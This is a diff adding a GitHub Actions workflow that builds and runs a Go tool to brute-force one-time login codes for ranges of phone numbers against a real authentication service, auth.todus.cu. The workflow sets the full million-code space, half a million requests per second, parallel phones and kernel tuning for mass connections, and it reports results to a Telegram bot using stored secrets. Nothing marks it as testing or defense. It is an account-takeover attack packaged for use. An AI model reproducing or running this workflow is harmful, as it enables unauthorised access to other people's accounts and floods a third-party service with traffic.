@@ -1,0 +1,100 @@
+name: brute
+
+on:
+  workflow_dispatch:
+    inputs:
+      start:
+        description: 'phone start'
+        required: true
+        default: '1879030000'
+      end:
+        description: 'phone end (inclusive)'
+        required: true
+        default: '1879030099'
+      rate:
+        description: 'requests per second'
+        required: true
+        default: '500000'
+      concurrency:
+        description: 'phones in parallel'
+        required: true
+        default: '100'
+      otp_max:
+        description: 'OTP space size'
+        required: true
+        default: '1000000'
+      ct_ttl_secs:
+        description: 'ct TTL in seconds (0 = no expiry)'
+        required: true
+        default: '300'
+      auth:
+        description: 'auth base URL (must be publicly reachable)'
+        required: true
+        default: 'https://auth.todus.cu'
+      timeout_secs:
+        description: 'HTTP timeout per request'
+        required: true
+        default: '5'
+      max_retries:
+        description: 'max retries per code'
+        required: true
+        default: '3'
+
+jobs:
+  brute:
+    runs-on: ubuntu-latest
+    timeout-minutes: 350
+    steps:
+      - name: Checkout
+        uses: actions/checkout@v4
+
+      - name: Setup Go
+        uses: actions/setup-go@v5
+        with:
+          go-version: '1.22'
+          cache: true
+
+      - name: Tune kernel
+        run: |
+          sudo sysctl -w net.core.somaxconn=65535 || true
+          sudo sysctl -w net.ipv4.tcp_max_syn_backlog=65535 || true
+          sudo sysctl -w net.ipv4.ip_local_port_range="10000 65535" || true
+          sudo sysctl -w net.ipv4.tcp_tw_reuse=1 || true
+
+      - name: Build
+        run: |
+          go mod download
+          go build -o brute -ldflags="-s -w" .
+
+      - name: Run brute
+        env:
+          TG_TOKEN: ${{ secrets.TG_TOKEN }}
+          TG_CHAT_ID: ${{ secrets.TG_CHAT_ID }}
+        run: |
+          ulimit -n 1048576 || true
+          ./brute \
+            -start ${{ inputs.start }} \
+            -end ${{ inputs.end }} \
+            -rate ${{ inputs.rate }} \
+            -parallel ${{ inputs.concurrency }} \
+            -workers 10 \
+            -otp-max ${{ inputs.otp_max }} \
+            -ct-ttl ${{ inputs.ct_ttl_secs }}s \
+            -auth "${{ inputs.auth }}" \
+            -timeout-secs ${{ inputs.timeout_secs }} \
+            -max-retries ${{ inputs.max_retries }} \
+            -tg-token "$TG_TOKEN" \
+            -tg-chat-id "$TG_CHAT_ID" \
+            -state estado.json \
+            -results resultados.ndjson
+
+      - name: Upload results
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: brute-results
+          path: |
+            resultados.ndjson
+            estado.json
+          retention-days: 7
+          if-no-files-found: ignore
